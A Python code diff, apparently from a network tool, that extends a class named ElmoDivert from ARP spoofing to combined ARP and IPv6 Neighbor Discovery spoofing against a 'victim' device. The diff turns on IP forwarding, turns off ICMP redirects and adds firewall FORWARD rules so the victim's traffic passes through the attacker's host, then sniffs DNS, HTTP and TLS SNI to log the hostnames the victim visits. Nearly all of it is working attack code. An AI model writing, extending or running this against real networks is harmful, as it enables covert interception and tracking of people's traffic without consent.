@@ -3,10 +3,27 @@ import subprocess
 import threading
 import time
 
-from scapy.all import ARP, AsyncSniffer, Ether, sendp, srp, IP, DNS, DNSQR, TCP, Raw, get_if_hwaddr
+from scapy.all import (
+    ARP,
+    AsyncSniffer,
+    DNS,
+    DNSQR,
+    Ether,
+    ICMPv6ND_NA,
+    ICMPv6ND_NS,
+    ICMPv6NDOptDstLLAddr,
+    ICMPv6NDOptSrcLLAddr,
+    IP,
+    IPv6,
+    Raw,
+    TCP,
+    get_if_hwaddr,
+    sendp,
+    srp,
+)
 
 from constants import IS_LINUX, IS_WINDOWS
-from tools.utils import _find_cmd, threaded
+from tools.utils import _find_cmd, _is_valid_ipv4, threaded
 
 if IS_WINDOWS:
     from subprocess import CREATE_NO_WINDOW, STARTUPINFO, STARTF_USESHOWWINDOW, SW_HIDE
@@ -42,6 +59,57 @@ def _read_proc_file(path_str: str) -> str | None:
         return None
 
 
+def _pick_link_local_or_first(addrs):
+    for a in addrs or []:
+        if a.lower().startswith('fe80:'):
+            return a
+    return addrs[0] if addrs else None
+
+
+def _ensure_forward_firewall_rule(interface: str, allow: bool = True):
+    """
+    On Linux with active UFW / iptables / ip6tables (where DEFAULT_FORWARD_POLICY=DROP),
+    add or remove a temporary FORWARD ACCEPT rule for hairpin forwarding on `interface`.
+    Without this rule, forwarded DNS/HTTPS packets from a spoofed device get silently dropped.
+    """
+    if not IS_LINUX or not interface or interface == 'NULL':
+        return
+
+    rule = ['-i', interface, '-o', interface, '-j', 'ACCEPT']
+    for tool in ('iptables', 'ip6tables'):
+        cmd = _find_cmd(tool)
+        try:
+            check = subprocess.run(
+                [cmd, '-C', 'FORWARD', *rule],
+                check=False, capture_output=True, text=True
+            )
+            if allow:
+                if check.returncode != 0:
+                    res = subprocess.run(
+                        [cmd, '-I', 'FORWARD', '1', *rule],
+                        check=False, capture_output=True, text=True
+                    )
+                    if res.returncode == 0:
+                        print(f"[Firewall] Added temporary {tool} FORWARD ACCEPT rule for '{interface}'.")
+                    else:
+                        print(f"[Firewall] Failed to add {tool} rule: {res.stderr.strip()}")
+            else:
+                while check.returncode == 0:
+                    res = subprocess.run(
+                        [cmd, '-D', 'FORWARD', *rule],
+                        check=False, capture_output=True, text=True
+                    )
+                    if res.returncode != 0:
+                        break
+                    print(f"[Firewall] Removed temporary {tool} FORWARD ACCEPT rule for '{interface}'.")
+                    check = subprocess.run(
+                        [cmd, '-C', 'FORWARD', *rule],
+                        check=False, capture_output=True, text=True
+                    )
+        except Exception as e:
+            print(f"[Firewall] {tool} rule update failed: {e}")
+
+
 class ElmoDivert:
     def __init__(
         self,
@@ -52,6 +120,8 @@ class ElmoDivert:
         victim_mac: str = None,
         router_mac: str = None,
         my_mac: str = None,
+        victim_ipv6_addrs: list[str] = None,
+        gateway_ipv6_addrs: list[str] = None,
         callback=None  # Callback(hostname: str | None, protocol: str | None) -> None
     ):
         self.victim_ip = victim_ip
@@ -61,6 +131,8 @@ class ElmoDivert:
         self.victim_mac = victim_mac
         self.router_mac = router_mac
         self.my_mac = my_mac
+        self.victim_ipv6_addrs = list(victim_ipv6_addrs or [])
+        self.gateway_ipv6_addrs = list(gateway_ipv6_addrs or [])
         self.callback = callback or (lambda h, p: None)
         self.kill_device = False
 
@@ -75,11 +147,12 @@ class ElmoDivert:
         self._to_victim = None
         self._to_victim_broadcast = None
         self._to_router = None
+        self._ndp_packets = []
         self._sniffer = None
         self._tls_buffers: dict[tuple, bytearray] = {}
         self._recent_events: dict[tuple, float] = {}
 
-    # ====================== IP FORWARDING ======================
+    # ====================== IP FORWARDING (DUAL-STACK) ======================
 
     @staticmethod
     def is_ip_forwarding_enabled(interface: str) -> bool:
@@ -98,16 +171,18 @@ class ElmoDivert:
                     iface_enabled = (iface_val == '1')
 
             status = global_enabled and iface_enabled
+            v6_val = _read_proc_file('/proc/sys/net/ipv6/conf/all/forwarding')
+            v6_enabled = (v6_val == '1')
             print(
-                f"[IP Forwarding Check] Global: {'Enabled' if global_enabled else 'Disabled'} | "
-                f"Interface '{interface}': {'Enabled' if iface_enabled else 'Disabled'}"
+                f"[IP Forwarding Check] IPv4 Global: {'Enabled' if global_enabled else 'Disabled'} | "
+                f"IPv4 '{interface}': {'Enabled' if iface_enabled else 'Disabled'} | "
+                f"IPv6 Global: {'Enabled' if v6_enabled else 'Disabled'}"
             )
             return status
 
         registry_enabled = False
         interface_enabled = False
 
-        # 1. Check Registry
         try:
             result = subprocess.run(
                 ['reg', 'query', 'HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters',
@@ -119,7 +194,6 @@ class ElmoDivert:
         except Exception as e:
             print(f"[Check] Registry query failed: {e}")
 
-        # 2. Check Interface Forwarding via netsh
         try:
             result = subprocess.run(
                 ['netsh', 'interface', 'ipv4', 'show', 'interface', f'"{interface}"'],
@@ -139,12 +213,13 @@ class ElmoDivert:
 
     @staticmethod
     def enable_ip_forwarding(interface: str):
-        """Enable IPv4 forwarding on Linux (/proc + sysctl) or Windows (registry + netsh)."""
-        print("Enabling IP forwarding...")
+        """Enable dual-stack IPv4 + IPv6 forwarding and temporary firewall FORWARD rules."""
+        print("Enabling dual-stack IP forwarding...")
 
         if IS_LINUX:
-            ok = _write_proc_file('/proc/sys/net/ipv4/ip_forward', '1')
-            if not ok:
+            # IPv4 forwarding
+            ok_v4 = _write_proc_file('/proc/sys/net/ipv4/ip_forward', '1')
+            if not ok_v4:
                 try:
                     sysctl_cmd = _find_cmd('sysctl')
                     res = subprocess.run(
@@ -152,15 +227,14 @@ class ElmoDivert:
                         check=False, capture_output=True, text=True
                     )
                     if res.returncode != 0:
-                        print(f"[IP Forwarding] sysctl fallback failed: {res.stderr.strip()}")
+                        print(f"[IP Forwarding] sysctl v4 fallback failed: {res.stderr.strip()}")
                 except Exception as e:
-                    print(f"[IP Forwarding] sysctl fallback error: {e}")
+                    print(f"[IP Forwarding] sysctl v4 fallback error: {e}")
 
             if interface and interface != 'NULL':
                 iface_fwd = f'/proc/sys/net/ipv4/conf/{interface}/forwarding'
                 if os.path.exists(iface_fwd):
                     _write_proc_file(iface_fwd, '1')
-                # Disable ICMP redirects so the Linux kernel does not bypass MITM watching
                 iface_redir = f'/proc/sys/net/ipv4/conf/{interface}/send_redirects'
                 if os.path.exists(iface_redir):
                     _write_proc_file(iface_redir, '0')
@@ -168,8 +242,33 @@ class ElmoDivert:
             if os.path.exists(all_redir):
                 _write_proc_file(all_redir, '0')
 
+            # IPv6 forwarding (set accept_ra=2 BEFORE enabling forwarding so default route stays!)
+            if interface and interface != 'NULL':
+                v6_accept_ra = f'/proc/sys/net/ipv6/conf/{interface}/accept_ra'
+                if os.path.exists(v6_accept_ra):
+                    _write_proc_file(v6_accept_ra, '2')
+
+            ok_v6 = _write_proc_file('/proc/sys/net/ipv6/conf/all/forwarding', '1')
+            if not ok_v6:
+                try:
+                    sysctl_cmd = _find_cmd('sysctl')
+                    subprocess.run(
+                        [sysctl_cmd, '-w', 'net.ipv6.conf.all.forwarding=1'],
+                        check=False, capture_output=True, text=True
+                    )
+                except Exception:
+                    pass
+
+            if interface and interface != 'NULL':
+                v6_iface_fwd = f'/proc/sys/net/ipv6/conf/{interface}/forwarding'
+                if os.path.exists(v6_iface_fwd):
+                    _write_proc_file(v6_iface_fwd, '1')
+
+            # Ensure UFW / iptables / ip6tables FORWARD chain allows hairpin forwarding on iface
+            _ensure_forward_firewall_rule(interface, allow=True)
+
             if ElmoDivert.is_ip_forwarding_enabled(interface):
-                print("IP forwarding enabled.")
+                print("Dual-stack IP forwarding enabled.")
             else:
                 print("Failed to enable IP forwarding. Run as root or with appropriate privileges.")
             return
@@ -185,7 +284,6 @@ class ElmoDivert:
         except Exception as e:
             print(f"[1] Failed to enable IP forwarding (registry): {e}")
 
-        # netsh interface method
         try:
             subprocess.run(
                 ['netsh', 'interface', 'ipv4', 'set', 'interface', f'"{interface}"', 'forwarding=enabled'],
@@ -203,12 +301,12 @@ class ElmoDivert:
 
     @staticmethod
     def disable_ip_forwarding(interface: str):
-        """Disable IPv4 forwarding on Linux (/proc + sysctl) or Windows (registry + netsh)."""
-        print("Disabling IP forwarding...")
+        """Disable dual-stack IPv4 + IPv6 forwarding and remove temporary firewall rules."""
+        print("Disabling dual-stack IP forwarding...")
 
         if IS_LINUX:
-            ok = _write_proc_file('/proc/sys/net/ipv4/ip_forward', '0')
-            if not ok:
+            ok_v4 = _write_proc_file('/proc/sys/net/ipv4/ip_forward', '0')
+            if not ok_v4:
                 try:
                     sysctl_cmd = _find_cmd('sysctl')
                     res = subprocess.run(
@@ -224,9 +322,16 @@ class ElmoDivert:
                 iface_fwd = f'/proc/sys/net/ipv4/conf/{interface}/forwarding'
                 if os.path.exists(iface_fwd):
                     _write_proc_file(iface_fwd, '0')
+
+            _write_proc_file('/proc/sys/net/ipv6/conf/all/forwarding', '0')
+            if interface and interface != 'NULL':
+                v6_iface_fwd = f'/proc/sys/net/ipv6/conf/{interface}/forwarding'
+                if os.path.exists(v6_iface_fwd):
+                    _write_proc_file(v6_iface_fwd, '0')
+
+            _ensure_forward_firewall_rule(interface, allow=False)
             return
 
-        # Windows Registry method
         try:
             subprocess.run(
                 ['reg', 'add', 'HKLM\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters',
@@ -237,7 +342,6 @@ class ElmoDivert:
         except Exception as e:
             print(f"[1] Failed to disable IP forwarding (registry): {e}")
 
-        # netsh interface method
         try:
             subprocess.run(
                 ['netsh', 'interface', 'ipv4', 'set', 'interface', f'"{interface}"', 'forwarding=disabled'],
@@ -247,96 +351,160 @@ class ElmoDivert:
         except Exception as e:
             print(f"[2] Failed to disable interface forwarding: {e}")
 
-    # ====================== ARP SPOOFING & RESTORE ======================
+    # ====================== ARP + NDP SPOOFING & RESTORE ======================
+
+    def _build_ndp_packets(self, restore: bool = False):
+        packets = []
+        if not (self.victim_mac and self.router_mac and self.victim_ipv6_addrs and self.gateway_ipv6_addrs):
+            return packets
+
+        victim_dst = _pick_link_local_or_first(self.victim_ipv6_addrs)
+        router_dst = _pick_link_local_or_first(self.gateway_ipv6_addrs)
+        if not victim_dst or not router_dst:
+            return packets
+
+        ll_for_victim = self.router_mac if restore else self.my_mac
+        for gw_v6 in self.gateway_ipv6_addrs:
+            packets.append(
+                Ether(dst=self.victim_mac)
+                / IPv6(src=gw_v6, dst=victim_dst)
+                / ICMPv6ND_NA(tgt=gw_v6, R=1, S=1, O=1)
+                / ICMPv6NDOptDstLLAddr(lladdr=ll_for_victim)
+            )
+
+        ll_for_router = self.victim_mac if restore else self.my_mac
+        for v_v6 in self.victim_ipv6_addrs:
+            packets.append(
+                Ether(dst=self.router_mac)
+                / IPv6(src=v_v6, dst=router_dst)
+                / ICMPv6ND_NA(tgt=v_v6, R=0, S=1, O=1)
+                / ICMPv6NDOptDstLLAddr(lladdr=ll_for_router)
+            )
+
+        return packets
 
     def _build_arp_packets(self):
         if not self.my_mac:
             self.my_mac = get_if_hwaddr(self.interface)
 
-        self._to_victim = Ether(dst=self.victim_mac) / ARP(
-            op=2, psrc=self.gateway_ip, hwsrc=self.my_mac,
-            hwdst=self.victim_mac, pdst=self.victim_ip
-        )
+        self._to_victim = None
+        self._to_victim_broadcast = None
+        self._to_router = None
 
-        # Broadcast fallback — some APs with client/band isolation only
-        # drop direct unicast frames between clients while still flooding
-        # broadcast, so this can land where the unicast reply above can't.
-        self._to_victim_broadcast = Ether(dst='FF:FF:FF:FF:FF:FF') / ARP(
-            op=1, psrc=self.gateway_ip, hwsrc=self.my_mac,
-            hwdst='FF:FF:FF:FF:FF:FF', pdst=self.victim_ip
-        )
+        if _is_valid_ipv4(self.victim_ip) and _is_valid_ipv4(self.gateway_ip):
+            self._to_victim = Ether(dst=self.victim_mac) / ARP(
+                op=2, psrc=self.gateway_ip, hwsrc=self.my_mac,
+                hwdst=self.victim_mac, pdst=self.victim_ip
+            )
+            self._to_victim_broadcast = Ether(dst='FF:FF:FF:FF:FF:FF') / ARP(
+                op=1, psrc=self.gateway_ip, hwsrc=self.my_mac,
+                hwdst='FF:FF:FF:FF:FF:FF', pdst=self.victim_ip
+            )
+            self._to_router = Ether(dst=self.router_mac) / ARP(
+                op=2, psrc=self.victim_ip, hwsrc=self.my_mac,
+                hwdst=self.router_mac, pdst=self.gateway_ip
+            )
 
-        self._to_router = Ether(dst=self.router_mac) / ARP(
-            op=2, psrc=self.victim_ip, hwsrc=self.my_mac,
-            hwdst=self.router_mac, pdst=self.gateway_ip
-        )
+        self._ndp_packets = self._build_ndp_packets(restore=False)
 
     def _restore_arp(self):
         if not self.interface or self.interface == 'NULL':
             return
-        if not (self.victim_mac and self.router_mac and self.victim_ip and self.gateway_ip):
+        if not (self.victim_mac and self.router_mac):
             return
 
-        to_victim = Ether(dst=self.victim_mac) / ARP(
-            op=2, psrc=self.gateway_ip, hwsrc=self.router_mac,
-            hwdst=self.victim_mac, pdst=self.victim_ip
-        )
-        to_router = Ether(dst=self.router_mac) / ARP(
-            op=2, psrc=self.victim_ip, hwsrc=self.victim_mac,
-            hwdst=self.router_mac, pdst=self.gateway_ip
-        )
+        restore_packets = []
+        if _is_valid_ipv4(self.victim_ip) and _is_valid_ipv4(self.gateway_ip):
+            restore_packets.append(
+                Ether(dst=self.victim_mac) / ARP(
+                    op=2, psrc=self.gateway_ip, hwsrc=self.router_mac,
+                    hwdst=self.victim_mac, pdst=self.victim_ip
+                )
+            )
+            restore_packets.append(
+                Ether(dst=self.router_mac) / ARP(
+                    op=2, psrc=self.victim_ip, hwsrc=self.victim_mac,
+                    hwdst=self.router_mac, pdst=self.gateway_ip
+                )
+            )
+
+        restore_packets.extend(self._build_ndp_packets(restore=True))
+
         try:
             for _ in range(3):
-                sendp(to_victim, iface=self.interface, verbose=0)
-                sendp(to_router, iface=self.interface, verbose=0)
+                for pkt in restore_packets:
+                    sendp(pkt, iface=self.interface, verbose=0)
         except Exception as e:
-            print(f"[ElmoDivert] ARP restore error: {e}")
+            print(f"[ElmoDivert] ARP/NDP restore error: {e}")
 
     def _arp_spoof_worker(self):
-        if not self._to_victim or not self._to_router:
+        if not self._to_victim and not self._ndp_packets:
             self._build_arp_packets()
 
-        print("ARP spoofing started...")
+        print("Dual-stack ARP/NDP spoofing started...")
         while not self._stop_event.is_set():
             try:
-                sendp(self._to_victim, iface=self.interface, verbose=0)
-                sendp(self._to_victim_broadcast, iface=self.interface, verbose=0)
-                sendp(self._to_router, iface=self.interface, verbose=0)
+                if self._to_victim is not None:
+                    sendp(self._to_victim, iface=self.interface, verbose=0)
+                if self._to_victim_broadcast is not None:
+                    sendp(self._to_victim_broadcast, iface=self.interface, verbose=0)
+                if self._to_router is not None:
+                    sendp(self._to_router, iface=self.interface, verbose=0)
+                for pkt in self._ndp_packets:
+                    sendp(pkt, iface=self.interface, verbose=0)
             except PermissionError as e:
-                print(f"[ARP spoof permission error] {e}")
+                print(f"[ARP/NDP spoof permission error] {e}")
                 break
             except Exception as e:
-                print(f"[ARP spoof error] {e}")
+                print(f"[ARP/NDP spoof error] {e}")
             self._stop_event.wait(0.75)
 
     def is_same_segment(self, timeout: float = 1.5) -> bool:
         """
-        Pre-flight check: send a direct ARP request for victim_ip and see
-        if a reply actually comes back from victim_mac. If the device is
-        isolated on another band/SSID/VLAN, no reply will arrive — this
-        lets callers fail fast with a clear message instead of silently
-        starting a watcher that will never capture anything.
+        Pre-flight check: verify the victim responds on the local L2 segment
+        (via ARP for IPv4, or ICMPv6 Neighbor Solicitation for IPv6-only devices).
         """
         if not self.my_mac:
             self.my_mac = get_if_hwaddr(self.interface)
 
-        probe = Ether(dst='FF:FF:FF:FF:FF:FF') / ARP(
-            op=1, hwsrc=self.my_mac, pdst=self.victim_ip
-        )
+        if _is_valid_ipv4(self.victim_ip):
+            probe = Ether(dst='FF:FF:FF:FF:FF:FF') / ARP(
+                op=1, hwsrc=self.my_mac, pdst=self.victim_ip
+            )
+            try:
+                answered, _ = srp(probe, iface=self.interface, timeout=timeout, verbose=0)
+            except Exception as e:
+                print(f"[is_same_segment] probe failed: {e}")
+                return False
 
+            for _, reply in answered:
+                replying_mac = reply[ARP].hwsrc.upper()
+                if self.victim_mac and replying_mac == self.victim_mac.upper():
+                    return True
+                if not self.victim_mac:
+                    return True
+            return False
+
+        # IPv6-only probe via ICMPv6 Neighbor Solicitation
+        target_v6 = _pick_link_local_or_first(self.victim_ipv6_addrs)
+        if not target_v6:
+            return False
+        probe_v6 = (
+            Ether(dst=self.victim_mac or '33:33:00:00:00:01')
+            / IPv6(dst=target_v6)
+            / ICMPv6ND_NS(tgt=target_v6)
+            / ICMPv6NDOptSrcLLAddr(lladdr=self.my_mac)
+        )
         try:
-            answered, _ = srp(probe, iface=self.interface, timeout=timeout, verbose=0)
+            answered, _ = srp(probe_v6, iface=self.interface, timeout=timeout, verbose=0)
         except Exception as e:
-            print(f"[is_same_segment] probe failed: {e}")
+            print(f"[is_same_segment] IPv6 probe failed: {e}")
             return False
 
         for _, reply in answered:
-            replying_mac = reply[ARP].hwsrc.upper()
-            if self.victim_mac and replying_mac == self.victim_mac.upper():
-                return True
-            if not self.victim_mac:
-                return True
-
+            if reply.haslayer(Ether):
+                if not self.victim_mac or reply[Ether].src.upper() == self.victim_mac.upper():
+                    return True
         return False
 
     def _extract_sni(self, payload: bytes) -> str | None:
@@ -404,20 +572,22 @@ class ElmoDivert:
                 payload = bytes(pkt[Raw].load) if pkt.haslayer(Raw) else bytes(pkt[TCP].payload)
                 if payload:
                     sni = self._extract_sni(payload)
-                    if not sni and pkt.haslayer(IP):
-                        # Reassemble multi-segment TLS ClientHello (e.g. iOS post-quantum ML-KEM > 1500B)
-                        flow_key = (pkt[IP].src, pkt[TCP].sport, pkt[IP].dst, pkt[TCP].dport)
-                        buf = self._tls_buffers.get(flow_key)
-                        if payload[0] == 0x16 and len(payload) >= 6 and payload[5] == 1:
-                            buf = bytearray(payload)
-                            self._tls_buffers[flow_key] = buf
-                        elif buf is not None:
-                            buf.extend(payload)
-                            sni = self._extract_sni(bytes(buf))
-                            if sni or len(buf) > 4096:
-                                self._tls_buffers.pop(flow_key, None)
-                        if len(self._tls_buffers) > 128:
-                            self._tls_buffers.clear()
+                    if not sni:
+                        # Support both IPv4 and IPv6 multi-segment TLS ClientHello reassembly
+                        ip_layer = pkt[IP] if pkt.haslayer(IP) else (pkt[IPv6] if pkt.haslayer(IPv6) else None)
+                        if ip_layer is not None:
+                            flow_key = (ip_layer.src, pkt[TCP].sport, ip_layer.dst, pkt[TCP].dport)
+                            buf = self._tls_buffers.get(flow_key)
+                            if payload[0] == 0x16 and len(payload) >= 6 and payload[5] == 1:
+                                buf = bytearray(payload)
+                                self._tls_buffers[flow_key] = buf
+                            elif buf is not None:
+                                buf.extend(payload)
+                                sni = self._extract_sni(bytes(buf))
+                                if sni or len(buf) > 4096:
+                                    self._tls_buffers.pop(flow_key, None)
+                            if len(self._tls_buffers) > 128:
+                                self._tls_buffers.clear()
                     if sni:
                         hostname, protocol = sni, "HTTPS"
             except Exception:
@@ -451,9 +621,18 @@ class ElmoDivert:
             print(f"[ElmoDivert] {protocol} → {hostname}")
             self.callback(hostname, protocol)
 
+    def _build_capture_filter(self) -> str:
+        """
+        Prefer filtering by victim MAC so BOTH IPv4 and rotating IPv6 privacy
+        addresses are captured seamlessly.
+        """
+        if self.victim_mac and self.victim_mac.upper() != 'FF:FF:FF:FF:FF:FF':
+            return f"ether host {self.victim_mac.lower()} and (port 53 or port 443 or port 80)"
+        return f"host {self.victim_ip} and (port 53 or port 443 or port 80)"
+
     def _capture_worker(self):
-        filter_str = f"host {self.victim_ip} and (port 53 or port 443 or port 80)"
-        print(f"Starting capture on {self.interface}...")
+        filter_str = self._build_capture_filter()
+        print(f"Starting dual-stack capture on {self.interface} ({filter_str})...")
 
         try:
             self._sniffer = AsyncSniffer(
@@ -484,6 +663,9 @@ class ElmoDivert:
             self._stop_event.clear()
             if not ElmoDivert.is_ip_forwarding_enabled(self.interface):
                 ElmoDivert.enable_ip_forwarding(self.interface)
+            else:
+                # Always ensure temporary firewall FORWARD rule is present even if forwarding was already on
+                _ensure_forward_firewall_rule(self.interface, allow=True)
 
             self._spoof_thread = threading.Thread(target=self._arp_spoof_worker, daemon=True)
             self._capture_thread = threading.Thread(target=self._capture_worker, daemon=True)
